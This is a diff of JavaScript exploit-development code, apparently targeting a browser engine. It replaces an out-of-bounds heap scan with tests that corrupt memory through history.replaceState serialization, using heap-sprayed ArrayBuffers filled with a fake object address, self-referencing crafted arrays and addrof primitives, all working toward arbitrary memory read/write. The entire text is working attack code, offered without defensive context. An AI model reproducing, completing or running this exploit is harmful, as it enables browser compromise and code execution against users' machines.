@@ -443,142 +443,98 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- OOB HEAP SCAN (v39) ---
-    // v38: AB metadata NOT corrupted. SSV only changes outer publicLength.
-    // Test: do post-corruption butterfly allocations land in OOB region?
-    // If yes, we can corrupt their contents via OOB write -> fakeobj.
+    // --- SELF-REF POSITION TEST (v40) ---
+    // v39: OOB is dead mmap. 0 hits before/after spray. Dead end.
+    // Does moving self-reference position change corruption type?
 
-    logger.info('Firing SSV...');
-    var corrupted = null;
-    for (var att = 0; att < 5; att++) {
-      try {
-        var crafted = new Array(0x10000);
-        var sprayLen = crafted.length - 3;
-        var spray = new Array(sprayLen);
-        spray[0] = BigInt(1);
-        spray[1] = new ArrayBuffer(0x40000);
-        spray[2] = new ArrayBuffer(0x40000);
-        for (var si = 3; si < sprayLen; si++) spray[si] = {};
-        crafted[0] = spray;
-        crafted[1] = {};
-        crafted[2] = crafted;
-        crafted[crafted.length - 6] = -64000;
-        var ab1u = new Uint32Array(spray[1]);
-        var ab2u = new Uint32Array(spray[2]);
-        for (var j = 0; j < ab1u.length; j += 2) {
-          ab1u[j] = fake_addr.lo; ab1u[j+1] = fake_addr.hi;
-        }
-        ab2u.set(ab1u);
-        history.replaceState(crafted, '');
-        crafted = null; spray = null; ab1u = null; ab2u = null;
-        var c = history.state;
-        history.replaceState(null, '');
-        if (c.length === 0x10000) continue;
-        corrupted = c;
-        logger.info('FIRED att=' + (att+1) + ' len=0x' + corrupted.length.toString(16));
-        break;
-      } catch(e) {
-        logger.info('att ' + (att+1) + ' err: ' + e.message);
-      }
-    }
-    if (!corrupted) throw new Error('SSV failed');
-
-    try {
-      logger.info('corrupted=0x' + addrof(corrupted)[0].toString(16));
-    } catch(e) {}
-
-    // PRE scan: check OOB before any new allocations
-    var preHits = 0;
-    for (var pi = 4; pi < 0x50000; pi += 0x40) {
-      if (corrupted[pi] !== undefined) {
-        preHits++;
-        if (preHits <= 5) {
-          var pv = corrupted[pi];
-          logger.info('PRE[0x' + pi.toString(16) + ']=' + typeof pv +
-            (typeof pv === 'number' ? ' ' + pv : ''));
-        }
-      }
-    }
-    logger.info('PRE scan: ' + preHits + ' hits');
-
-    // Post-corruption spray: 2000 small arrays with marker doubles
-    var victims = [];
-    for (var vi = 0; vi < 2000; vi++) {
-      victims.push([7777.0 + vi, 8888.0 + vi, 6666.0 + vi, 5555.0 + vi]);
-    }
-    logger.info('Sprayed 2000 arrays');
-
-    // POST scan: same OOB region
-    var postHits = 0;
-    var firstHitIdx = -1;
-    for (var qi = 4; qi < 0x50000; qi += 0x40) {
-      if (corrupted[qi] !== undefined) {
-        if (firstHitIdx < 0) firstHitIdx = qi;
-        postHits++;
-        if (postHits <= 10) {
-          var qv = corrupted[qi];
-          var qs = 'POST[0x' + qi.toString(16) + ']=' + typeof qv;
-          if (typeof qv === 'number') qs += ' ' + qv;
-          else if (typeof qv === 'object' && qv !== null) {
-            qs += ' isArr=' + Array.isArray(qv);
-            try { qs += ' addr=0x' + addrof(qv)[0].toString(16); } catch(e){}
+    function ssvTest(label, buildFn) {
+      logger.info('=== ' + label + ' ===');
+      for (var att = 0; att < 5; att++) {
+        try {
+          var crafted = new Array(0x10000);
+          var sprayLen = crafted.length - 3;
+          var spray = new Array(sprayLen);
+          spray[0] = BigInt(1);
+          spray[1] = new ArrayBuffer(0x40000);
+          spray[2] = new ArrayBuffer(0x40000);
+          for (var si = 3; si < sprayLen; si++) spray[si] = {};
+          var ab1u = new Uint32Array(spray[1]);
+          var ab2u = new Uint32Array(spray[2]);
+          for (var j = 0; j < ab1u.length; j += 2) {
+            ab1u[j] = fake_addr.lo; ab1u[j+1] = fake_addr.hi;
           }
-          logger.info(qs);
-        }
-      }
-    }
-    logger.info('POST scan: ' + postHits + ' hits, first=0x' +
-      (firstHitIdx >= 0 ? firstHitIdx.toString(16) : 'none'));
-
-    // Fine scan around first hit if any
-    if (firstHitIdx >= 0) {
-      logger.info('--- FINE scan ---');
-      var fs = Math.max(4, firstHitIdx - 20);
-      var fe = Math.min(0x50000, firstHitIdx + 60);
-      for (var fi = fs; fi < fe; fi++) {
-        var fv = corrupted[fi];
-        if (fv !== undefined) {
-          var fvs = 'F[0x' + fi.toString(16) + ']=' + typeof fv;
-          if (typeof fv === 'number') {
-            fvs += ' ' + fv;
-            var mk = Math.round(fv - 7777.0);
-            if (mk >= 0 && mk < 2000 && Math.abs(fv - (7777.0 + mk)) < 0.01) {
-              fvs += ' MARKER[' + mk + '][0]';
-            }
-            var mk2 = Math.round(fv - 8888.0);
-            if (mk2 >= 0 && mk2 < 2000 && Math.abs(fv - (8888.0 + mk2)) < 0.01) {
-              fvs += ' MARKER[' + mk2 + '][1]';
+          ab2u.set(ab1u);
+          buildFn(crafted, spray);
+          history.replaceState(crafted, '');
+          crafted = null; spray = null; ab1u = null; ab2u = null;
+          var c = history.state;
+          history.replaceState(null, '');
+          if (c.length === 0x10000) continue;
+          logger.info('FIRED att=' + (att+1) + ' len=0x' + c.length.toString(16));
+          for (var ci = 0; ci < 4; ci++) {
+            try {
+              var cv = c[ci];
+              var cs = 'c[' + ci + ']=' + typeof cv;
+              if (typeof cv === 'object' && cv !== null) {
+                cs += ' isArr=' + Array.isArray(cv);
+                cs += ' isSelf=' + (cv === c);
+                try { cs += ' a=0x' + addrof(cv)[0].toString(16); } catch(e2){}
+                if (Array.isArray(cv)) cs += ' len=' + cv.length;
+              } else if (typeof cv === 'number') {
+                var _cb = new ArrayBuffer(8); var _cf = new Float64Array(_cb); var _cu = new Uint32Array(_cb);
+                _cf[0] = cv; cs += ' lo=0x' + _cu[0].toString(16) + ' hi=0x' + _cu[1].toString(16);
+              }
+              logger.info(cs);
+            } catch(e3) {
+              logger.info('c[' + ci + '] ERR: ' + e3.message);
             }
           }
-          logger.info(fvs);
+          return c;
+        } catch(e) {
+          logger.info('att ' + (att+1) + ' err: ' + e.message);
         }
       }
+      logger.info(label + ': NO FIRE');
+      return null;
     }
 
-    // Also try larger butterfly spray if no hits
-    if (postHits === 0) {
-      logger.info('--- No small-array hits. Trying 200 larger arrays ---');
-      var bigVictims = [];
-      for (var bvi = 0; bvi < 200; bvi++) {
-        var ba = new Array(64);
-        for (var bj = 0; bj < 64; bj++) ba[bj] = 3333.0 + bvi * 64 + bj;
-        bigVictims.push(ba);
-      }
-      var bigHits = 0;
-      for (var bi2 = 4; bi2 < 0x50000; bi2 += 0x20) {
-        if (corrupted[bi2] !== undefined) {
-          bigHits++;
-          if (bigHits <= 5) {
-            var bv2 = corrupted[bi2];
-            logger.info('BIG[0x' + bi2.toString(16) + ']=' + typeof bv2 +
-              (typeof bv2 === 'number' ? ' ' + bv2 : ''));
-          }
-        }
-      }
-      logger.info('BIG scan: ' + bigHits + ' hits');
-    }
+    // A: self-ref at index 0, spray at index 1
+    var rA = ssvTest('A: selfref@0', function(crafted, spray) {
+      crafted[0] = crafted;
+      crafted[1] = spray;
+      crafted[2] = {};
+      crafted[crafted.length - 6] = -64000;
+    });
+    rA = null;
 
-    throw new Error('v39 OOB heap scan complete');
+    // B: self-ref at last index
+    var rB = ssvTest('B: selfref@last', function(crafted, spray) {
+      crafted[0] = spray;
+      crafted[1] = {};
+      crafted[crafted.length - 1] = crafted;
+      crafted[crafted.length - 6] = -64000;
+    });
+    rB = null;
+
+    // C: mutual ref through spray
+    var rC = ssvTest('C: mutual ref', function(crafted, spray) {
+      spray[spray.length - 1] = crafted;
+      crafted[0] = spray;
+      crafted[1] = {};
+      crafted[2] = {};
+      crafted[crafted.length - 6] = -64000;
+    });
+    rC = null;
+
+    // D: double self-ref at 1 and 2
+    var rD = ssvTest('D: double@1,2', function(crafted, spray) {
+      crafted[0] = spray;
+      crafted[1] = crafted;
+      crafted[2] = crafted;
+      crafted[crafted.length - 6] = -64000;
+    });
+
+    throw new Error('v40 self-ref position test complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
